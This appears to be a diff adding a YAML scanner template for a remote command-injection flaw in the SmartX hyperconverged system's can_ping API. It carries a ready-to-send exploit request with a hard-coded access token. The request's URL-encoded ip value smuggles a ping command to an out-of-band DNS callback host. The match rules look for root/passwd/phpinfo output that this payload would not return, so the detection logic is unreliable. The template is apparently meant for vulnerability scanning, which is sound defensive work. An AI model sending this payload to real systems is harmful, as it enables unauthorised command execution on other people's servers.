@@ -1,0 +1,124 @@
+Id:
+VulnIde: 'vuln-Tss-4768'
+Name: 'SmartX 超融合系统 远程命令执行漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/api/v2/deployment/can_ping?ip=%70%69%6e%67%20%2d%6e%63%20%32%20%32%30%32%33%2e%31%62%30%34%35%30%37%30%2e%64%6e%73%2e%31%34%33%33%2e%65%75%2e%6f%72%67'
+    Headers: |-
+      Accept: */*
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/104.0.5112.102 Safari/537.36
+      X-SmartX-Token: e79b85fc18b7402fbcc0391fe8d7d24c
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】SmartX 超融合系统 远程命令执行漏洞
+  
+  【复现要点（语料节选）】
+  %3Cbr%3ESmartX 超融合系统 远程命令执行漏洞，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+   %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240516/6646104537017.docx" title="SmartX 超融合系统 远程命令执行漏洞.docx"%3ESmartX 超融合系统 远程命令执行漏洞.docx%3C/a%3E %3C/img%3E
+  %3C/p%3E
+  %3Cbr%3E%3Cbr%3E
+  
+  代码分析
+  首先找到蓝图路由的位置
+  发现/api/v2/deployment的蓝图为deploy_bp。
+  通过查找deploy_bp已注册的路由找到can_ping路由。
+  跟入IP.can_ping发现，此处存在命令注入。
+  收起
+  漏洞利用与分析
+  http://172.23.80.150/
+  无需安装，即可复现。能看到安装界面，说明默认服务已经启动。
+  GET /api/v2/deployment/can_ping?ip=%70%69%6e%67%20%2d%6e%63%20%32%20%32%30%32%33%2e%31%62%30%34%35%30%37%30%2e%64%6e%73%2e%31%34%33%33%2e%65%75%2e%6f%72%67 HTTP/1.1
+  Host: 172.23.80.150
+  Accept-Encoding: gzip, deflate
+  Accept: */*
+  Accept-Language: en-US;q=0.9,en;q=0.8
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/104.0.5112.102 Safari/537.36
+  Connection: close
+  X-SmartX-Token: e79b85fc18b7402fbcc0391fe8d7d24c
+  Cache-Control: max-age=0
+  收起
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-5649）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=105649
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: SmartX 超融合系统 远程命令执行漏洞
+    Description: |
+      【语料描述】SmartX 超融合系统 远程命令执行漏洞
+      
+      【复现要点（语料节选）】
+      %3Cbr%3ESmartX 超融合系统 远程命令执行漏洞，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+       %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240516/6646104537017.docx" title="SmartX 超融合系统 远程命令执行漏洞.docx"%3ESmartX 超融合系统 远程命令执行漏洞.docx%3C/a%3E %3C/img%3E
+      %3C/p%3E
+      %3Cbr%3E%3Cbr%3E
+      
+      代码分析
+      首先找到蓝图路由的位置
+      发现/api/v2/deployment的蓝图为deploy_bp。
+      通过查找deploy_bp已注册的路由找到can_ping路由。
+      跟入IP.can_ping发现，此处存在命令注入。
+      收起
+      漏洞利用与分析
+      http://172.23.80.150/
+      无需安装，即可复现。能看到安装界面，说明默认服务已经启动。
+      GET /api/v2/deployment/can_ping?ip=%70%69%6e%67%20%2d%6e%63%20%32%20%32%30%32%33%2e%31%62%30%34%35%30%37%30%2e%64%6e%73%2e%31%34%33%33%2e%65%75%2e%6f%72%67 HTTP/1.1
+      Host: 172.23.80.150
+      Accept-Encoding: gzip, deflate
+      Accept: */*
+      Accept-Language: en-US;q=0.9,en;q=0.8
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/104.0.5112.102 Safari/537.36
+      Connection: close
+      X-SmartX-Token: e79b85fc18b7402fbcc0391fe8d7d24c
+      Cache-Control: max-age=0
+      收起
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-5649）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-5649)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-5649). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
